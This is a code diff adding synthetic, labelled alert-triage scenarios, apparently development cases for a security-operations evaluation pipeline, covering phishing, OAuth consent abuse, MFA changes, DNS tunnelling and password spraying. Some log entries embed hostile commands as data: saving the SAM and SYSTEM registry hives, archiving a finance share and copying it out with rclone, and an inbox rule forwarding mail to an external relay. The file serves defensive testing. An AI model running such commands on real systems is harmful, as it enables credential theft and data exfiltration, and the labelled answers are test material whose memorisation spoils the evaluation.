@@ -489,6 +489,180 @@ def scenarios(b) -> None:
                 [ft_rid, ft_click])
 
 
+# --- Milestone 4 development cases ------------------------------------------------------------------
+# Written by the pipeline author (not the independent held-out author) to build worker coverage for
+# session theft, MFA-method changes, OAuth consent, inbox rules, mass outbound mail, archive staging and
+# exfiltration tools, credential-hive dumps, DNS-over-HTTPS tunnelling and slow password spraying.
+# All on T0+5 (after every earlier development alert, so their evidence windows are unaffected).
+
+def audit(b, when, op, who, ip, category="UserManagement", target="", app="", permissions="", rule="", detail="",
+          result="success"):
+    return b.add("AuditLogs", TimeGenerated=ts(when), OperationName=op, Category=category, InitiatedBy=upn(who),
+                 TargetResource=target or upn(who), Result=result, IPAddress=ip, AppDisplayName=app,
+                 Permissions=permissions, RuleAction=rule, Detail=detail)
+
+
+def coverage_scenarios(b) -> None:
+    U = {n: upn(n) for n in ("kai.berg", "pia.lund", "raj.mehta", "sara.cohen", "nora.quinn", "omar.reyes",
+                             "frank.mensah", "grace.lee", "ivy.patel", "carol.silva")}
+    D = 5
+
+    def email(when, sender, rcpt, subject, threat="Phish", urls=1, attachments=0):
+        return b.email(when, sender, rcpt, subject, threat=threat, urls=urls, attachments=attachments)
+
+    # H25 adversary-in-the-middle: lure click, session used from a new IP by a scripted client, inbox rule.
+    e, mid = email(day(D, 9, 0), "it-support@corp-login.example.net", U["kai.berg"], "Password expiry notice")
+    c = b.click(day(D, 9, 4), "https://corp-login.example.net/owa/auth", U["kai.berg"], mid)
+    s1 = signin(b, day(D, 9, 6), "kai.berg", "203.0.113.201", "DE", ua="axios/1.6.8",
+                app="Office 365 Exchange Online", client="Mobile Apps and Desktop clients")
+    r = audit(b, day(D, 9, 12), "New-InboxRule", "kai.berg", "203.0.113.201", category="Exchange",
+              rule="ForwardTo:collect@mailbox-relay.example.org;MarkAsRead", detail="Rule name: ..")
+    b.alert("H25", "anomalous_signin", "Anomalous sign-in properties", "High", day(D, 9, 11),
+            {"user": U["kai.berg"], "ip": "203.0.113.201"},
+            f"Sign-in for {U['kai.berg']} from 203.0.113.201 (DE) with an unfamiliar client application.",
+            "true_positive", "The account was used from a new IP by a scripted client two minutes after the user "
+            "clicked a look-alike login link, then an inbox rule forwarding mail externally was created.",
+            [c, s1, r])
+
+    # H26 new-country sign-in followed by a new MFA method from the same IP; no travel notice.
+    s1 = signin(b, day(D, 10, 30), "pia.lund", "198.51.100.240", "TH")
+    r = audit(b, day(D, 10, 41), "User registered security info", "pia.lund", "198.51.100.240",
+              detail="Authenticator app added")
+    b.alert("H26", "anomalous_signin", "Anomalous sign-in location", "Medium", day(D, 10, 45),
+            {"user": U["pia.lund"], "ip": "198.51.100.240"},
+            f"Successful sign-in for {U['pia.lund']} from 198.51.100.240 (TH), a location not commonly used.",
+            "needs_escalation", "A first sign-in from TH followed eleven minutes later by a new authenticator app "
+            "from the same IP. It could be a traveller replacing a phone or an attacker adding persistence; "
+            "someone has to reach the user.", [s1, r])
+
+    # H27 OAuth consent phishing.
+    e, mid = email(day(D, 11, 0), "share@docs-viewer.example.net", U["raj.mehta"], "Document shared with you")
+    c = b.click(day(D, 11, 5), "https://docs-viewer.example.net/open?id=55120", U["raj.mehta"], mid)
+    r = audit(b, day(D, 11, 6), "Consent to application", "raj.mehta", "198.51.100.37",
+              category="ApplicationManagement", app="DocViewer Pro",
+              permissions="User.Read Mail.Read Mail.Send offline_access")
+    b.alert("H27", "phishing_delivered", "Phishing email delivered", "Medium", day(D, 11, 10),
+            {"user": U["raj.mehta"], "sender": "share@docs-viewer.example.net", "message_id": mid,
+             "url": "https://docs-viewer.example.net/open?id=55120"},
+            f'Email from share@docs-viewer.example.net to {U["raj.mehta"]} was delivered and flagged as '
+            f'phishing: "Document shared with you"',
+            "true_positive", "The user clicked and one minute later granted an unknown app mail read, send and "
+            "offline access.", [e, c, r])
+
+    # H28 consent to an approved app after a flagged vendor email.
+    b.add("Watchlist", Item="ExpenseFlow", ItemType="app", Category="approved_oauth_app",
+          Note="Approved expense-management integration")
+    e, mid = email(day(D, 11, 30), "notifications@expenseflow.example.org", U["sara.cohen"],
+                   "Connect your expense account")
+    c = b.click(day(D, 11, 34), "https://expenseflow.example.org/connect", U["sara.cohen"], mid)
+    r = audit(b, day(D, 11, 35), "Consent to application", "sara.cohen", "198.51.100.38",
+              category="ApplicationManagement", app="ExpenseFlow", permissions="User.Read Calendars.Read")
+    b.alert("H28", "phishing_delivered", "Phishing email delivered", "Low", day(D, 11, 40),
+            {"user": U["sara.cohen"], "sender": "notifications@expenseflow.example.org", "message_id": mid,
+             "url": "https://expenseflow.example.org/connect"},
+            f'Email from notifications@expenseflow.example.org to {U["sara.cohen"]} was delivered and flagged as '
+            f'phishing: "Connect your expense account"',
+            "benign", "Onboarding mail from the approved expense app; the user consented to that approved app with "
+            "low-risk permissions.", [e, r])
+
+    # H29 password-protected split archive of a share, then rclone to an external host.
+    p1 = b.proc(day(D, 1, 15), "WS-FRANK01", "frank.mensah", "7z.exe",
+                '"C:\\Program Files\\7-Zip\\7z.exe" a -pQ4x! -mhe=on -v200m C:\\ProgramData\\cache\\q4.7z '
+                '\\\\SRV-FILE01\\finance$\\*', "cmd.exe")
+    p2 = b.proc(day(D, 1, 40), "WS-FRANK01", "frank.mensah", "rclone.exe",
+                "C:\\ProgramData\\cache\\rclone.exe copy C:\\ProgramData\\cache drop:incoming --no-check-certificate",
+                "cmd.exe")
+    n = b.net(day(D, 1, 41), "WS-FRANK01", "203.0.113.205", 22, "rclone.exe")
+    b.alert("H29", "suspicious_process", "Suspicious process launched", "High", day(D, 1, 45),
+            {"host": "WS-FRANK01", "user": U["frank.mensah"]},
+            "rclone.exe started on WS-FRANK01 at 01:40.",
+            "true_positive", "At night the finance share was packed into a password-protected split archive and "
+            "copied off with rclone to an unknown external host.", [p1, p2, n])
+
+    # H30 nightly log compression on a server (no password, no split, internal paths).
+    p1 = b.proc(day(D, 2, 0), "SRV-FILE01", "SYSTEM", "7z.exe",
+                '"C:\\Program Files\\7-Zip\\7z.exe" a D:\\logs\\archive\\iis-2026-11-20.7z D:\\logs\\iis\\*.log',
+                "logrotate.exe")
+    sa = b.add("SecurityAlert", TimeGenerated=ts(day(D - 7, 2, 5)), AlertName="Suspicious process launched",
+               Severity="Low", Entities=["SRV-FILE01"], Status="Closed", Classification="BenignPositive")
+    b.alert("H30", "suspicious_process", "Suspicious process launched", "Low", day(D, 2, 5),
+            {"host": "SRV-FILE01"}, "7z.exe started on SRV-FILE01 by SYSTEM.",
+            "benign", "Nightly log rotation compressing IIS logs into a local archive folder; the same alert was "
+            "closed as benign a week earlier.", [p1, sa])
+
+    # H31 SAM and SYSTEM hives saved to disk.
+    p1 = b.proc(day(D, 3, 20), "WS-GRACE01", "grace.lee", "reg.exe",
+                "reg.exe save HKLM\\SAM C:\\Windows\\Temp\\s.hiv /y", "powershell.exe",
+                "powershell.exe -nop -w hidden")
+    p2 = b.proc(day(D, 3, 20, 10), "WS-GRACE01", "grace.lee", "reg.exe",
+                "reg.exe save HKLM\\SYSTEM C:\\Windows\\Temp\\y.hiv /y", "powershell.exe",
+                "powershell.exe -nop -w hidden")
+    b.alert("H31", "suspicious_process", "Suspicious process launched", "High", day(D, 3, 25),
+            {"host": "WS-GRACE01", "user": U["grace.lee"]}, "reg.exe ran twice on WS-GRACE01 at 03:20.",
+            "true_positive", "The SAM and SYSTEM hives were saved to Temp from hidden PowerShell at 03:20, which "
+            "is how local password hashes are extracted.", [p1, p2])
+
+    # H32 DNS-over-HTTPS tunnel from a non-browser process.
+    launcher = b.proc(day(D, 9, 58), "WS-IVY01", "ivy.patel", "synchost.exe",
+                      "C:\\Users\\ivy.patel\\AppData\\Roaming\\syncsvc\\synchost.exe", "explorer.exe")
+    alphabet = "abcdefghijklmnopqrstuvwxyz234567"
+    conns = []
+    for i in range(40):
+        label = "".join(b.rng.choice(alphabet) for _ in range(52))
+        conns.append(b.net(day(D, 10, 0, 30 * i + b.rng.randint(0, 2)), "WS-IVY01", "198.51.100.150", 443,
+                           "synchost.exe",
+                           f"https://resolver.dnsfast.example/dns-query?name={label}.t.cdn-sync.example.net&type=TXT"))
+    b.alert("H32", "c2_beacon", "Possible C2 beaconing", "Medium", day(D, 10, 25),
+            {"host": "WS-IVY01", "ip": "198.51.100.150"},
+            "WS-IVY01 made 40 connections to 198.51.100.150:443 at regular intervals.",
+            "true_positive", "A binary in AppData sends DNS-over-HTTPS queries with long encoded names every 30 s; "
+            "DNS tunnelling for command and control.", [launcher, conns[0], conns[1]])
+
+    # H33 browser DNS-over-HTTPS to the resolver set by policy.
+    b.add("Watchlist", Item="198.51.100.151", ItemType="ip", Category="known_cdn",
+          Note="Corporate DNS-over-HTTPS resolver (browser policy)", ExpectedProcesses=["firefox.exe", "msedge.exe"])
+    conns = [b.net(day(D, 14, 0, 40 * i + b.rng.randint(0, 2)), "WS-CAROL01", "198.51.100.151", 443, "firefox.exe",
+                   "https://doh.corp-dns.example/dns-query?dns=AAABAAABAAAAAAAAA3d3dwdleGFtcGxlA2NvbQAAAQAB")
+             for i in range(20)]
+    b.alert("H33", "c2_beacon", "Possible C2 beaconing", "Low", day(D, 14, 15),
+            {"host": "WS-CAROL01", "ip": "198.51.100.151"},
+            "WS-CAROL01 made 20 connections to 198.51.100.151:443 at regular intervals.",
+            "benign", "Firefox resolving names through the corporate DNS-over-HTTPS resolver configured by "
+            "browser policy.", [conns[0]])
+
+    # H34 low-and-slow password spray.
+    targets = ["lena.fischer", "mo.haddad", "nora.quinn", "omar.reyes", "pia.lund", "raj.mehta", "sara.cohen",
+               "tom.walsh", "uma.rao", "alice.nguyen"]
+    fails = [signin(b, day(D, 0, 0) + timedelta(minutes=70 * i), n, "203.0.113.206", "US", result="50126",
+                    ua=UA_GENERIC) for i, n in enumerate(targets)]
+    b.alert("H34", "password_spray", "Multiple failed sign-ins", "Low", day(D, 12, 0), {"ip": "203.0.113.206"},
+            "10 failed sign-ins from 203.0.113.206 over 11 hours.",
+            "true_positive", "One failed attempt per account every 70 minutes across ten accounts from an IP no user "
+            "has used: a slow spray built to stay under rate limits.", fails[:3])
+
+    # H35 new-country sign-in, MFA method added, then mass mail to external addresses.
+    s1 = signin(b, day(D, 15, 0), "nora.quinn", "203.0.113.207", "BR")
+    r = audit(b, day(D, 15, 2), "User registered security info", "nora.quinn", "203.0.113.207",
+              detail="Phone number added")
+    sent = [email(day(D, 15, 5 + i), U["nora.quinn"], f"ap{i}@invoices-partner{i % 4}.example.org",
+                  "Updated payment details", threat="", urls=0, attachments=1)[0] for i in range(14)]
+    b.alert("H35", "anomalous_signin", "Anomalous sign-in location", "High", day(D, 15, 25),
+            {"user": U["nora.quinn"], "ip": "203.0.113.207"},
+            f"Successful sign-in for {U['nora.quinn']} from 203.0.113.207 (BR), a location not commonly used.",
+            "true_positive", "A first sign-in from BR, a phone number added as an MFA method two minutes later, then "
+            "fourteen 'updated payment details' emails to external addresses.", [s1, r, sent[0]])
+
+    # H36 VPN sign-in; MFA method changed from the user's own home IP.
+    s1 = signin(b, day(D, 16, 0), "omar.reyes", "192.0.2.10", "NL")
+    r = audit(b, day(D, 16, 30), "User changed default security info", "omar.reyes", "198.51.100.35",
+              detail="Default method changed to authenticator app")
+    b.alert("H36", "anomalous_signin", "Anomalous sign-in location", "Low", day(D, 16, 5),
+            {"user": U["omar.reyes"], "ip": "192.0.2.10"},
+            f"Sign-in for {U['omar.reyes']} from 192.0.2.10 (NL), outside the user's home country.",
+            "benign", "Corporate VPN egress the user uses regularly; the MFA change came from the user's own home "
+            "IP.", [s1, r, b.ref["wl:192.0.2.10"]])
+
+
 def datetime_of(row):
     from datetime import datetime
     return datetime.strptime(gd.time_key(row), "%Y-%m-%dT%H:%M:%SZ").replace(tzinfo=gd.UTC)
@@ -501,6 +675,7 @@ def build():
     trim_background_for_travel(b)
     static_extras(b)
     scenarios(b)
+    coverage_scenarios(b)
     return b
 
 
